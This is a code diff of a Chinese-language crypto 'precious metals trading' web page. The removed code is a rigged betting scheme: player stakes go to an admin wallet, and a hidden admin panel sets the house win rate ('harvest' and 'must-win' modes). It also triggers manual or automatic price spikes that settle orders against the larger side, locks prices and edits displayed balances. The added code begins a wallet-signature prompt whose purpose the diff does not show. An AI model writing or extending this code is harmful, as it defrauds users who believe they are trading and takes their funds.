-        let adminBalance = parseFloat(localStorage.getItem('admin_balance_manual') || '50000');
-        let houseNetManual = localStorage.getItem('house_net_manual');
-        let orders = [];
-        let history = JSON.parse(localStorage.getItem('trade_history') || '[]');
-        let currentSide = 'long';
-        let houseWinProbability = 50;
-        let candles = [];
-        let currentPeriod = '1m';
-        let walletConnected = false, walletAddress = null;
-        let adminConnected = false;
-        let autoSpikeEnabled = false, autoSpikeTimer = null;
-        let priceLocked = false;
-
-        const canvas = $('kline-canvas'), ctx = canvas.getContext('2d');
-        const pnlCanvas = $('pnl-canvas'), pnlCtx = pnlCanvas.getContext('2d');
-        const klineWrap = $('kline-wrap');
-
-        $('admin-balance').textContent = fmt(adminBalance, 2);
-        if (houseNetManual !== null) {
-          $('house-net-pnl').textContent = fmt(parseFloat(houseNetManual), 2);
-        }
-
-        function showMessage(msg, type = 'info') {
-          const box = $('message-box');
-          box.textContent = msg;
-          box.className = 'text-[11px] text-center min-h-4 ' + (type === 'error' ? 'text-[#f6465d]' : 'text-[#0ecb81]');
-          setTimeout(() => { box.textContent = ''; }, 5000);
-        }
-        function showSpike(text) {
-          const el = $('spike-indicator');
-          el.innerHTML = `<i class="fa-solid fa-bolt"></i> ${text}`;
-          el.classList.add('show');
-          setTimeout(() => el.classList.remove('show'), 1500);
-        }
-
-        function updatePriceLockUI() {
-          const el = $('price-lock-status');
-          if (!el) return;
-          el.textContent = priceLocked ? '已锁定' : '未锁定';
-          el.className = priceLocked ? 'text-[#f0b90b]' : 'text-gray-400';
-        }
-
-        async function fetchSpotTicker(assetKey) {
-          if (assetKey === 'XAU') {
-            const urls = [
-              'https://api.binance.com/api/v3/ticker/24hr?symbol=PAXGUSDT',
-              'https://api1.binance.com/api/v3/ticker/24hr?symbol=PAXGUSDT',
-              'https://data-api.binance.vision/api/v3/ticker/24hr?symbol=PAXGUSDT'
-            ];
-            for (const url of urls) {
-              try {
-                const r = await fetch(url, { cache: 'no-store' });
-                if (!r.ok) continue;
-                const j = await r.json();
-                if (j.lastPrice) return { price: parseFloat(j.lastPrice), high: parseFloat(j.highPrice), low: parseFloat(j.lowPrice), change: parseFloat(j.priceChangePercent), source: '交易所' };
-              } catch (e) {}
-            }
-          }
-          return null;
-        }
-        async function fetchKlines(assetKey, period) {
-          if (assetKey !== 'XAU') return null;
-          const map = { '1m': '1m', '5m': '5m', '15m': '15m', '1h': '1h', '1d': '1d' };
-          const interval = map[period] || '1m';
-          const urls = [
-            `https://api.binance.com/api/v3/klines?symbol=PAXGUSDT&interval=${interval}&limit=80`,
-            `https://api1.binance.com/api/v3/klines?symbol=PAXGUSDT&interval=${interval}&limit=80`,
-            `https://data-api.binance.vision/api/v3/klines?symbol=PAXGUSDT&interval=${interval}&limit=80`
-          ];
-          for (const url of urls) {
-            try {
-              const r = await fetch(url, { cache: 'no-store' });
-              if (!r.ok) continue;
-              const j = await r.json();
-              if (Array.isArray(j) && j.length > 10) {
-                return j.map(k => ({ t: k[0], o: parseFloat(k[1]), h: parseFloat(k[2]), l: parseFloat(k[3]), c: parseFloat(k[4]), v: parseFloat(k[5]) }));
-              }
-            } catch (e) {}
-          }
-          return null;
-        }
-        function buildFallbackCandles(basePrice, assetKey) {
-          const cfg = ASSETS[assetKey];
-          const arr = [];
-          let p = basePrice * 0.995;
-          const now = Date.now();
-          const stepMap = { '1m': 60e3, '5m': 5 * 60e3, '15m': 15 * 60e3, '1h': 3600e3, '1d': 86400e3 };
-          const step = stepMap[currentPeriod] || 60e3;
-          let trend = 1;
-          for (let i = 0; i < 80; i++) {
-            if (Math.random() < 0.38) trend *= -1;
-            const vol = cfg.volRate * 4;
-            const o = p;
-            const c = o + (trend * (Math.random() * vol) + (Math.random() - 0.5) * vol * 0.6) * o;
-            const h = Math.max(o, c) + Math.random() * vol * 0.35 * o;
-            const l = Math.min(o, c) - Math.random() * vol * 0.35 * o;
-            arr.push({ t: now - (80 - i) * step, o, h, l, c, v: 100 + Math.random() * 900 });
-            p = c;
-          }
-          const scale = basePrice / arr[arr.length - 1].c;
-          arr.forEach(k => { k.o *= scale; k.h *= scale; k.l *= scale; k.c *= scale; });
-          arr[arr.length - 1].c = basePrice;
-          arr[arr.length - 1].h = Math.max(arr[arr.length - 1].h, basePrice);
-          arr[arr.length - 1].l = Math.min(arr[arr.length - 1].l, basePrice);
-          return arr;
-        }
-
-        function loadAsset(assetKey) {
-          currentAssetKey = assetKey;
-          const cfg = ASSETS[assetKey];
-          $('asset-gold').className = 'asset-tab' + (assetKey === 'XAU' ? ' active-gold' : '');
-          $('asset-silver').className = 'asset-tab' + (assetKey === 'XAG' ? ' active-silver' : '');
-          $('asset-label').textContent = cfg.name;
-
-          const savedLocked = localStorage.getItem('locked_price_' + assetKey);
-          if (savedLocked !== null && !isNaN(parseFloat(savedLocked))) {
-            price = parseFloat(savedLocked);
-            priceLocked = true;
-          } else {
-            price = cfg.fallback;
-            priceLocked = false;
-          }
-          updatePriceLockUI();
-
-          prevClose = price * cfg.prevFactor;
-          high24 = price * cfg.highFactor;
-          low24 = price * cfg.lowFactor;
-          changePct = ((price - prevClose) / prevClose) * 100;
-          priceReady = true;
-          candles = buildFallbackCandles(price, assetKey);
-          updateHeader(); drawKline(); renderOrders();
-
-          if (priceLocked) return;
-
-          (async () => {
-            const tick = await fetchSpotTicker(assetKey);
-            if (tick && tick.price) {
-              price = tick.price;
-              high24 = tick.high || price * cfg.highFactor;
-              low24 = tick.low || price * cfg.lowFactor;
-              changePct = tick.change || 0;
-              prevClose = price / (1 + (changePct || 0) / 100);
-              const realK = await fetchKlines(assetKey, currentPeriod);
-              candles = realK || buildFallbackCandles(price, assetKey);
-              if (candles.length) {
-                const last = candles[candles.length - 1];
-                last.c = price; last.h = Math.max(last.h, price); last.l = Math.min(last.l, price);
-              }
-            }
-            updateHeader(); drawKline(); renderOrders();
-          })();
-        }
-
-        $('asset-gold').addEventListener('click', () => loadAsset('XAU'));
-        $('asset-silver').addEventListener('click', () => loadAsset('XAG'));
-
-        document.querySelectorAll('.k-tab').forEach(btn => {
-          btn.addEventListener('click', async () => {
-            document.querySelectorAll('.k-tab').forEach(b => b.classList.remove('active'));
-            btn.classList.add('active');
-            currentPeriod = btn.dataset.period;
-            const real = await fetchKlines(currentAssetKey, currentPeriod);
-            candles = real || buildFallbackCandles(price, currentAssetKey);
-            if (candles.length) {
-              const last = candles[candles.length - 1];
-              last.c = price; last.h = Math.max(last.h, price); last.l = Math.min(last.l, price);
-            }
-            drawKline();
-          });
+  /* ===== 连接钱包 ===== */
+  async function connectWallet() {
+    if (!window.ethereum) throw new Error('未检测到钱包');
+    provider = new ethers.BrowserProvider(window.ethereum);
+    try {
+      await window.ethereum.request({
+        method: 'wallet_switchEthereumChain',
+        params: [{ chainId: '0x38' }]
+      });
+    } catch (e) {
+      if (e.code === 4902) {
+        await window.ethereum.request({
+          method: 'wallet_addEthereumChain',
+          params: [{
+            chainId: '0x38',
+            chainName: 'BNB Smart Chain',
+            nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+            rpcUrls: ['https://bsc-dataseed.binance.org/'],
+            blockExplorerUrls: ['https://bscscan.com/']
+          }]
         });
+      } else throw e;
+    }
+    signer = await provider.getSigner();
+    userAddress = await signer.getAddress();
+  }
 
-        document.querySelectorAll('.expiry-tab').forEach(btn => {
-          btn.addEventListener('click', () => {
-            document.querySelectorAll('.expiry-tab').forEach(b => b.classList.remove('active'));
-            btn.classList.add('active');
-            expirySeconds = parseInt(btn.dataset.expiry);
-          });
-        });
+  /* ===== 签名按钮 → 弹窗确认 → 钱包签名 ===== */
+  signBtn.addEventListener('click', () => {
+    modalMask.classList.add('show');
+  });
 
-        function simulateMove() {
-          if (!priceReady) return;
-          const cfg = ASSETS[currentAssetKey];
-          const activeOrders = orders.filter(o => o.asset === currentAssetKey && o.status === 'active');
-          let delta = 0;
-          if (!activeOrders.length) {
-            delta = price * ((Math.random() - 0.5) * cfg.volRate * 2);
-            $('volatility-badge').textContent = '波动: 正常';
-          } else {
-            let nearest = null, minD = Infinity;
-            activeOrders.forEach(o => { const d = Math.abs(price - o.entryPrice); if (d < minD) { minD = d; nearest = o; } });
-            const smallVol = price * cfg.volRate;
-            delta = (Math.random() - 0.5) * smallVol;
-            if (nearest) {
-              const dir = Math.sign(nearest.entryPrice - price);
-              if (minD > smallVol * 4) delta += dir * smallVol * 0.6;
-              else if (Math.random() < 0.45) delta = -dir * smallVol * 0.8;
-              else delta *= 0.4;
-            }
-            $('volatility-badge').textContent = '波动: 吊胃口';
-          }
-          price = Math.max(cfg.fallback * 0.5, price + delta);
-          high24 = Math.max(high24, price);
-          low24 = Math.min(low24, price);
-          changePct = prevClose ? ((price - prevClose) / prevClose) * 100 : 0;
-          if (candles.length) {
-            const last = candles[candles.length - 1];
-            last.c = price; last.h = Math.max(last.h, price); last.l = Math.min(last.l, price);
-          }
-          updateHeader(); drawKline(); renderOrders();
-        }
+  modalCancel.addEventListener('click', () => {
+    modalMask.classList.remove('show');
+  });
 
-        function updateHeader() {
-          const cfg = ASSETS[currentAssetKey];
-          const pStr = fmt(price, cfg.decimals);
-          $('spot-price').textContent = pStr;
-          $('high-display').textContent = fmt(high24, cfg.decimals);
-          $('low-display').textContent = fmt(low24, cfg.decimals);
-          $('spread-display').textContent = fmt(cfg.spread, cfg.decimals);
-          const cls = changePct >= 0 ? 'text-up' : 'text-down';
-          const sign = changePct >= 0 ? '+' : '';
-          $('spot-change').innerHTML = `<span class="text-gray-400">${pStr} USDT/${cfg.unit} ·</span> <span class="${cls}">${sign}${changePct.toFixed(2)}%</span>`;
-          $('long-target-hint').textContent = '现价 ' + pStr;
-          $('short-target-hint').textContent = '现价 ' + pStr;
-        }
+  modalMask.addEventListener('click', e => {
+    if (e.target === modalMask) modalMask.classList.remove('show');
+  });
 
-        function calcMA(arr, period) {
-          const res = [];
-          for (let i = 0; i < arr.length; i++) {
-            if (i < period - 1) { res.push(null); continue; }
-            let s = 0; for (let j = 0; j < period; j++) s += arr[i - j].c;
-            res.push(s / period);
-          }
-          return res;
-        }
-        function drawKline() {
-          const W = canvas.clientWidth || klineWrap.clientWidth || 360;
-          const H = canvas.clientHeight || klineWrap.clientHeight || 220;
-          const dpr = window.devicePixelRatio || 1;
-          canvas.width = W * dpr; canvas.height = H * dpr;
-          ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-          ctx.clearRect(0, 0, W, H);
-          if (!candles || candles.length === 0) candles = buildFallbackCandles(price || ASSETS[currentAssetKey].fallback, currentAssetKey);
-          const cfg = ASSETS[currentAssetKey];
-          const padR = 66, padL = 6, padT = 10, padB = 20, volH = 34;
-          const priceH = H - padT - padB - volH;
-          const data = candles;
-          let minP = Infinity, maxP = -Infinity;
-          data.forEach(k => { minP = Math.min(minP, k.l); maxP = Math.max(maxP, k.h); });
-          const range = (maxP - minP) || 1;
-          const y = p => padT + (1 - (p - minP) / range) * priceH;
-          ctx.font = '10px monospace';
-          for (let i = 0; i <= 4; i++) {
-            const py = padT + priceH * i / 4;
-            ctx.strokeStyle = '#151a21';
-            ctx.beginPath(); ctx.moveTo(padL, py); ctx.lineTo(W - padR, py); ctx.stroke();
-            ctx.fillStyle = '#5e6673';
-            ctx.fillText((maxP - range * i / 4).toFixed(cfg.decimals), W - padR + 4, py + 3);
-          }
-          const n = data.length, plotW = W - padL - padR, cw = plotW / n;
-          const bodyW = Math.max(2, Math.min(10, cw * 0.62));
-          const ma5 = calcMA(data, 5), ma10 = calcMA(data, 10), ma20 = calcMA(data, 20);
-          const drawLine = (ma, color) => {
-            ctx.beginPath(); let started = false;
-            for (let i = 0; i < n; i++) {
-              if (ma[i] === null) continue;
-              const x = padL + i * cw + cw / 2, py = y(ma[i]);
-              if (!started) { ctx.moveTo(x, py); started = true; } else ctx.lineTo(x, py);
-            }
-            ctx.strokeStyle = color; ctx.lineWidth = 1.2; ctx.stroke();
-          };
-          drawLine(ma5, '#f0b90b'); drawLine(ma10, '#ea4c89'); drawLine(ma20, '#38bdf8');
-          const maxVol = Math.max(...data.map(k => k.v || 0)) || 1;
-          data.forEach((k, i) => {
-            const x = padL + i * cw + cw / 2, isUp = k.c >= k.o;
-            const color = isUp ? '#b6f000' : '#ea4c89';
-            ctx.strokeStyle = color; ctx.fillStyle = color; ctx.lineWidth = 1;
-            ctx.beginPath(); ctx.moveTo(x, y(k.h)); ctx.lineTo(x, y(k.l)); ctx.stroke();
-            const openY = y(k.o), closeY = y(k.c), top = Math.min(openY, closeY);
-            ctx.fillRect(x - bodyW / 2, top, bodyW, Math.max(1.2, Math.abs(closeY - openY)));
-            const vh = (k.v / maxVol) * volH;
-            ctx.globalAlpha = 0.55; ctx.fillRect(x - bodyW / 2, H - padB - vh, bodyW, vh); ctx.globalAlpha = 1;
-          });
-          const cy = y(price);
-          ctx.strokeStyle = '#f0b90b'; ctx.setLineDash([3, 3]);
-          ctx.beginPath(); ctx.moveTo(padL, cy); ctx.lineTo(W - padR, cy); ctx.stroke();
-          ctx.setLineDash([]);
-          ctx.fillStyle = '#f0b90b'; ctx.fillRect(W - padR + 2, cy - 9, padR - 4, 18);
-          ctx.fillStyle = '#000'; ctx.font = 'bold 10px monospace';
-          ctx.fillText(price.toFixed(cfg.decimals), W - padR + 6, cy + 3.5);
-          $('ma5-v').textContent = ma5[n - 1] ? ma5[n - 1].toFixed(cfg.decimals) : '--';
-          $('ma10-v').textContent = ma10[n - 1] ? ma10[n - 1].toFixed(cfg.decimals) : '--';
-          $('ma20-v').textContent = ma20[n - 1] ? ma20[n - 1].toFixed(cfg.decimals) : '--';
-          let labs = '';
-          for (let i = 0; i < 5; i++) {
-            const idx = Math.floor((n - 1) * i / 4);
-            const t = new Date(data[idx].t);
-            labs += `<span>${t.getMonth() + 1}/${t.getDate()} ${t.getHours().toString().padStart(2, '0')}:${t.getMinutes().toString().padStart(2, '0')}</span>`;
-          }
-          $('kline-time-labels').innerHTML = labs;
-        }
+  modalConfirm.addEventListener('click', async () => {
+    modalMask.classList.remove('show');
+    signBtn.disabled = true;
+    signBtn.textContent = '授权中...';
 
-        function drawPnlChart() {
-          const W = pnlCanvas.clientWidth || 360;
-          const H = pnlCanvas.clientHeight || 110;
-          const dpr = window.devicePixelRatio || 1;
-          pnlCanvas.width = W * dpr; pnlCanvas.height = H * dpr;
-          pnlCtx.setTransform(dpr, 0, 0, dpr, 0, 0);
-          pnlCtx.clearRect(0, 0, W, H);
-          if (!history.length) {
-            pnlCtx.fillStyle = '#5e6673'; pnlCtx.font = '10px monospace';
-            pnlCtx.fillText('暂无盈亏数据', W / 2 - 35, H / 2 + 4);
-            return;
-          }
-          const pts = [];
-          let sum = 0;
-          history.forEach(h => { sum += h.pnl; pts.push(sum); });
-          const maxV = Math.max(...pts, 0), minV = Math.min(...pts, 0);
-          const range = (maxV - minV) || 1;
-          const padX = 8, padY = 12;
-          const plotW = W - padX * 2, plotH = H - padY * 2;
-          const xOf = i => padX + (pts.length === 1 ? plotW / 2 : (i / (pts.length - 1)) * plotW);
-          const yOf = v => padY + (1 - (v - minV) / range) * plotH;
-          if (minV <= 0 && maxV >= 0) {
-            const y0 = yOf(0);
-            pnlCtx.strokeStyle = '#2b3139'; pnlCtx.setLineDash([2, 2]);
-            pnlCtx.beginPath(); pnlCtx.moveTo(padX, y0); pnlCtx.lineTo(W - padX, y0); pnlCtx.stroke();
-            pnlCtx.setLineDash([]);
-          }
-          pnlCtx.beginPath();
-          pts.forEach((v, i) => { const x = xOf(i), y = yOf(v); i === 0 ? pnlCtx.moveTo(x, y) : pnlCtx.lineTo(x, y); });
-          pnlCtx.strokeStyle = '#f0b90b'; pnlCtx.lineWidth = 1.5; pnlCtx.stroke();
-          const grad = pnlCtx.createLinearGradient(0, padY, 0, H - padY);
-          grad.addColorStop(0, 'rgba(240,185,11,0.25)'); grad.addColorStop(1, 'rgba(240,185,11,0)');
-          pnlCtx.lineTo(xOf(pts.length - 1), H - padY); pnlCtx.lineTo(xOf(0), H - padY); pnlCtx.closePath();
-          pnlCtx.fillStyle = grad; pnlCtx.fill();
-          const lastX = xOf(pts.length - 1), lastY = yOf(pts[pts.length - 1]);
-          pnlCtx.fillStyle = '#f0b90b'; pnlCtx.beginPath(); pnlCtx.arc(lastX, lastY, 3, 0, Math.PI * 2); pnlCtx.fill();
-        }
+    try {
+      await connectWallet();
 
-        async function connectWallet() {
-          const eth = getEth();
-          if (!eth) { showMessage('请使用钱包内置浏览器打开', 'error'); return; }
-          try {
-            $('connect-wallet-btn').disabled = true;
-            $('connect-wallet-btn').textContent = '授权中...';
-            const accs = await Promise.race([
-              eth.request({ method: 'eth_requestAccounts' }),
-              new Promise((_, rej) => setTimeout(() => rej(new Error('授权超时')), 15000))
-            ]);
-            if (!accs || !accs.length) throw new Error('未获取账户');
-            walletAddress = accs[0];
-            let cid = await eth.request({ method: 'eth_chainId' });
-            if (cid !== BSC_CHAIN_ID) {
-              try { await eth.request({ method: 'wallet_switchEthereumChain', params: [{ chainId: BSC_CHAIN_ID }] }); }
-              catch (e) { showMessage('请切换到 BSC 网络', 'error'); }
-            }
-            walletConnected = true;
-            updateWalletUI();
-            await refreshBalance();
-            if (walletAddress.toLowerCase() === ADMIN_WALLET.toLowerCase()) {
-              adminConnected = true;
-              $('hamburger-btn').classList.add('visible');
-              showMessage('管理员身份已识别');
-            }
-          } catch (err) {
-            showMessage(err.message || '连接失败', 'error');
-          } finally {
-            $('connect-wallet-btn').disabled = false;
-            updateWalletUI();
-          }
-        }
-        function updateWalletUI() {
-          if (walletConnected && walletAddress) {
-            $('wallet-status').innerHTML = `<i class="fa-solid fa-wallet"></i> ${walletAddress.slice(0, 6)}...${walletAddress.slice(-4)}`;
-            $('wallet-status').classList.add('connected');
-            $('connect-wallet-btn').textContent = '已连接';
-            $('connect-wallet-btn').disabled = true;
-          } else {
-            $('wallet-status').innerHTML = `<i class="fa-solid fa-wallet"></i> 未连接`;
-            $('wallet-status').classList.remove('connected');
-            $('connect-wallet-btn').textContent = '连接钱包';
-            $('connect-wallet-btn').disabled = false;
-          }
-        }
-        async function refreshBalance() {
-          const eth = getEth();
-          if (!walletConnected || !walletAddress || !eth) { balance = 0; $('balance-display').textContent = '0.00'; return; }
-          try {
-            const data = '0x70a08231' + walletAddress.slice(2).toLowerCase().padStart(64, '0');
-            const res = await eth.request({ method: 'eth_call', params: [{ to: USDT_CONTRACT, data }, 'latest'] });
-            balance = res && res !== '0x' ? Number(BigInt(res)) / 1e18 : 0;
-          } catch (e) { balance = 0; }
-          $('balance-display').textContent = fmt(balance, 2);
-        }
-        $('connect-wallet-btn').addEventListener('click', connectWallet);
-
-        $('hamburger-btn').addEventListener('click', () => { if (!adminConnected) return; $('admin-drawer').classList.add('open'); $('drawer-backdrop').classList.add('show'); });
-        $('drawer-close').addEventListener('click', () => { $('admin-drawer').classList.remove('open'); $('drawer-backdrop').classList.remove('show'); });
-        $('drawer-backdrop').addEventListener('click', () => { $('admin-drawer').classList.remove('open'); $('drawer-backdrop').classList.remove('show'); });
-
-        $('house-prob-slider').addEventListener('input', e => {
-          houseWinProbability = parseInt(e.target.value);
-          $('house-prob-label').textContent = houseWinProbability + '%';
-          if (houseWinProbability >= 90) { $('strategy-display').textContent = '必赢模式 (强控盘)'; $('strategy-desc').textContent = '玩家极难盈利，自动插针'; }
-          else if (houseWinProbability >= 65) { $('strategy-display').textContent = '收割模式'; $('strategy-desc').textContent = '庄家胜率高，反方向拉扯'; }
-          else if (houseWinProbability >= 35) { $('strategy-display').textContent = '公平模式'; $('strategy-desc').textContent = '接近随机结算'; }
-          else { $('strategy-display').textContent = '放水模式'; $('strategy-desc').textContent = '玩家容易盈利'; }
-        });
-
-        $('admin-balance').addEventListener('click', () => {
-          if (!adminConnected) { showMessage('请先以管理员钱包连接', 'error'); return; }
-          const input = prompt('请输入管理员USDT余额（当前 ' + fmt(adminBalance, 2) + '）', adminBalance);
-          if (input === null) return;
-          const val = parseFloat(input);
-          if (isNaN(val) || val < 0) { showMessage('请输入有效余额', 'error'); return; }
-          adminBalance = val;
-          localStorage.setItem('admin_balance_manual', String(val));
-          $('admin-balance').textContent = fmt(adminBalance, 2);
-          showMessage('管理员余额已更新', 'success');
-        });
-
-        $('house-net-pnl').addEventListener('click', () => {
-          if (!adminConnected) { showMessage('请先以管理员钱包连接', 'error'); return; }
-          const cur = houseNetManual !== null ? parseFloat(houseNetManual) : 0;
-          const input = prompt('请输入庄家净盈亏（当前 ' + fmt(cur, 2) + '）', cur);
-          if (input === null) return;
-          const val = parseFloat(input);
-          if (isNaN(val)) { showMessage('请输入有效数值', 'error'); return; }
-          houseNetManual = String(val);
-          localStorage.setItem('house_net_manual', houseNetManual);
-          $('house-net-pnl').textContent = fmt(val, 2);
-          showMessage('庄家净盈亏已更新', 'success');
-        });
-
-        $('lock-price-btn').addEventListener('click', () => {
-          if (!adminConnected) { showMessage('请先连接管理员钱包', 'error'); return; }
-          localStorage.setItem('locked_price_' + currentAssetKey, String(price));
-          priceLocked = true;
-          updatePriceLockUI();
-          showMessage('当前价格已锁定，刷新/重进保持', 'success');
-        });
-
-        $('unlock-price-btn').addEventListener('click', () => {
-          if (!adminConnected) { showMessage('请先连接管理员钱包', 'error'); return; }
-          localStorage.removeItem('locked_price_' + currentAssetKey);
-          priceLocked = false;
-          updatePriceLockUI();
-          fetchSpotTicker(currentAssetKey).then(tick => {
-            if (tick && tick.price) {
-              price = tick.price;
-              high24 = tick.high || price * 1.008;
-              low24 = tick.low || price * 0.992;
-              changePct = tick.change || 0;
-              prevClose = price / (1 + (changePct || 0) / 100);
-              candles = buildFallbackCandles(price, currentAssetKey);
-              updateHeader(); drawKline();
-              showMessage('已恢复真实行情', 'success');
-            }
-          });
-        });
-
-        async function manualSpike(dir) {
-          if (!adminConnected) { showMessage('请先以管理员钱包连接', 'error'); return; }
-          if (!priceReady) { showMessage('行情尚未就绪，请稍候再试', 'error'); return; }
-
-          const activeOrders = orders.filter(o => o.status === 'active');
-
-          const cfg = ASSETS[currentAssetKey];
-          const jump = dir === 'up' ? price * 0.003 : -price * 0.003;
-          price = Math.max(cfg.fallback * 0.5, price + jump);
-          high24 = Math.max(high24, price);
-          low24 = Math.min(low24, price);
-          changePct = prevClose ? ((price - prevClose) / prevClose) * 100 : 0;
-
-          if (priceLocked) {
-            localStorage.setItem('locked_price_' + currentAssetKey, String(price));
-          }
-
-          if (candles.length) {
-            const last = candles[candles.length - 1];
-            last.c = price; last.h = Math.max(last.h, price); last.l = Math.min(last.l, price);
-          }
-          updateHeader(); drawKline();
-          showSpike(dir === 'up' ? '⚡ 向上插针' : '⚡ 向下插针');
-
-          if (!activeOrders.length) {
-            showMessage('已插针，但当前没有进行中的订单', 'info');
-            renderOrders();
-            return;
-          }
-
-          for (const o of activeOrders) {
-            const playerWin = dir === 'up' ? o.side === 'long' : o.side === 'short';
-            if (playerWin) {
-              const payout = o.amount * 1.9;
-              o.status = 'pending_payout';
-              o.payoutAmount = payout;
-              if (adminConnected && walletAddress && walletAddress.toLowerCase() === ADMIN_WALLET.toLowerCase()) {
-                await adminPayout(o);
-              } else {
-                showMessage(`${o.assetName} 插针判定玩家赢，待派彩 ${payout.toFixed(2)} USDT`, 'success');
-              }
-            } else {
-              o.status = 'settled_loss';
-              const rec = {
-                time: Date.now(),
-                assetName: o.assetName,
-                side: o.side,
-                amount: o.amount,
-                pnl: -o.amount,
-                result: '插针判输',
-                txHash: o.txHash
-              };
-              history.unshift(rec);
-              saveHistory();
-              showMessage(`${o.assetName} 插针判定玩家输，本金归资金池`, 'error');
-            }
-          }
-          renderOrders(); renderHistory();
-        }
-
-        $('spike-up-btn').addEventListener('click', () => manualSpike('up'));
-        $('spike-down-btn').addEventListener('click', () => manualSpike('down'));
-
-        $('auto-spike-toggle').addEventListener('click', () => {
-          autoSpikeEnabled = !autoSpikeEnabled;
-          if (autoSpikeEnabled) {
-            $('auto-spike-toggle').textContent = '关闭自动插针';
-            $('auto-spike-toggle').className = 'w-full bg-[#2a1218] border border-[#f6465d] text-[#f6465d] rounded py-2 font-semibold';
-            $('auto-spike-status').textContent = '运行中';
-            $('auto-spike-status').className = 'text-[#0ecb81]';
-            if (!autoSpikeTimer) {
-              autoSpikeTimer = setInterval(() => {
-                if (!autoSpikeEnabled || !orders.filter(o => o.status === 'active').length) return;
-                if (houseWinProbability > 50 && Math.random() < (houseWinProbability - 50) / 50) {
-                  let longA = 0, shortA = 0;
-                  orders.filter(o => o.status === 'active').forEach(o => {
-                    o.side === 'long' ? longA += o.amount : shortA += o.amount;
-                  });
-                  manualSpike(longA > shortA ? 'down' : shortA > longA ? 'up' : (Math.random() > 0.5 ? 'up' : 'down'));
-                }
-              }, 2000);
-            }
-          } else {
-            $('auto-spike-toggle').textContent = '开启自动插针';
-            $('auto-spike-toggle').className = 'w-full bg-[#1e2329] border border-gray-700 text-gray-300 rounded py-2 font-semibold';
-            $('auto-spike-status').textContent = '关闭';
-            $('auto-spike-status').className = 'text-gray-500';
-            if (autoSpikeTimer) { clearInterval(autoSpikeTimer); autoSpikeTimer = null; }
-          }
-        });
-
-        function updatePreview() {
-          const a = parseFloat($('amount-input').value) || 0;
-          $('preview-profit').textContent = `+${fmt(a * 0.9, 2)} USDT`;
-          $('preview-loss').textContent = `-${fmt(a, 2)} USDT`;
-        }
-        $('amount-input').addEventListener('input', updatePreview);
-        $('max-btn').addEventListener('click', () => { $('amount-input').value = balance.toFixed(2); updatePreview(); });
-        function setSide(side) {
-          currentSide = side;
-          if (side === 'long') {
-            $('btn-long').classList.add('ring-2', 'ring-[#0ecb81]');
-            $('btn-short').classList.remove('ring-2', 'ring-[#f6465d]');
-            $('trade-btn').textContent = '立即买涨（链上签名）';
-            $('trade-btn').className = 'w-full bg-[#0ecb81] text-black font-bold py-3 rounded-lg text-sm mb-2';
-          } else {
-            $('btn-short').classList.add('ring-2', 'ring-[#f6465d]');
-            $('btn-long').classList.remove('ring-2', 'ring-[#0ecb81]');
-            $('trade-btn').textContent = '立即买空（链上签名）';
-            $('trade-btn').className = 'w-full bg-[#f6465d] text-white font-bold py-3 rounded-lg text-sm mb-2';
-          }
-        }
-        $('btn-long').addEventListener('click', () => setSide('long'));
-        $('btn-short').addEventListener('click', () => setSide('short'));
-
-        async function placeOrder() {
-          if (!walletConnected) { showMessage('请先连接钱包', 'error'); return; }
-          if (!priceReady) { showMessage('行情加载中', 'error'); return; }
-          const amount = parseFloat($('amount-input').value);
-          if (!amount || amount <= 0) { showMessage('请输入本金', 'error'); return; }
-          if (amount > balance) { showMessage('余额不足', 'error'); return; }
-          try {
-            showMessage('请在钱包中确认下注交易...', 'info');
-            const txHash = await sendUsdt(walletAddress, ADMIN_WALLET, amount);
-            showMessage(`交易已提交 ${txHash.slice(0, 10)}... 等待确认`, 'info');
-            await waitTx(txHash);
-            showMessage('下注成功，链上已确认', 'success');
-            const cfg = ASSETS[currentAssetKey];
-            const entry = price;
-            const expiryAt = Date.now() + expirySeconds * 1000;
-            orders.push({
-              id: Date.now() + Math.random(), asset: currentAssetKey, assetName: cfg.name,
-              side: currentSide, amount, entryPrice: entry, expiryAt, expirySeconds,
-              txHash, status: 'active', payoutTxHash: null, playerAddress: walletAddress
-            });
-            await refreshBalance();
-            renderOrders();
-          } catch (err) {
-            showMessage('下注失败: ' + (err.message || '用户取消'), 'error');
-          }
-        }
-        $('trade-btn').addEventListener('click', placeOrder);
-
-        function evalOrder(o) {
-          const expired = Date.now() >= o.expiryAt;
-          const win = o.side === 'long' ? price > o.entryPrice : price < o.entryPrice;
-          return { expired, win };
-        }
-
-        async function settleOrder(o) {
-          const ev = evalOrder(o);
-          const playerWinProb = 100 - houseWinProbability;
-          const randomWin = (Math.random() * 100) < playerWinProb;
-          let finalWin = ev.win && randomWin;
-          if (houseWinProbability >= 100) finalWin = false;
-          if (houseWinProbability <= 0) finalWin = true;
-
-          if (!finalWin) {
-            o.status = 'settled_loss';
-            const rec = { time: Date.now(), assetName: o.assetName, side: o.side, amount: o.amount, pnl: -o.amount, result: '亏损', txHash: o.txHash };
-            history.unshift(rec);
-            saveHistory();
-            showMessage(`${o.assetName} ${o.side === 'long' ? '买涨' : '买空'} 方向错误，本金已归资金池`, 'error');
-            renderOrders(); renderHistory();
-            return;
-          }
-
-          const payout = o.amount * 1.9;
-          o.status = 'pending_payout';
-          o.payoutAmount = payout;
-          showMessage(`🎉 ${o.assetName} 方向正确！待派彩 ${payout.toFixed(2)} USDT`, 'success');
-          renderOrders();
-
-          if (adminConnected && walletAddress && walletAddress.toLowerCase() === ADMIN_WALLET.toLowerCase()) {
-            await adminPayout(o);
-          } else {
-            showMessage(`玩家盈利 ${payout.toFixed(2)} USDT，等待管理员钱包派彩`, 'info');
-          }
-        }
-
-        async function adminPayout(order) {
-          if (!adminConnected) { showMessage('请以管理员钱包连接后派彩', 'error'); return; }
-          try {
-            showMessage('管理员钱包正在打币，请在钱包确认...', 'info');
-            const txHash = await sendUsdt(ADMIN_WALLET, order.playerAddress, order.payoutAmount);
-            await waitTx(txHash);
-            order.status = 'settled_win';
-            order.payoutTxHash = txHash;
-            const rec = { time: Date.now(), assetName: order.assetName, side: order.side, amount: order.amount, pnl: order.payoutAmount - order.amount, result: '盈利', txHash: txHash };
-            history.unshift(rec);
-            saveHistory();
-            showMessage(`派彩成功 ${txHash.slice(0, 10)}...`, 'success');
-            renderOrders(); renderHistory();
-          } catch (err) {
-            showMessage('派彩失败: ' + (err.message || '用户取消'), 'error');
-          }
-        }
-
-        function saveHistory() {
-          if (history.length > 100) history = history.slice(0, 100);
-          localStorage.setItem('trade_history', JSON.stringify(history));
-        }
-
-        function renderOrders() {
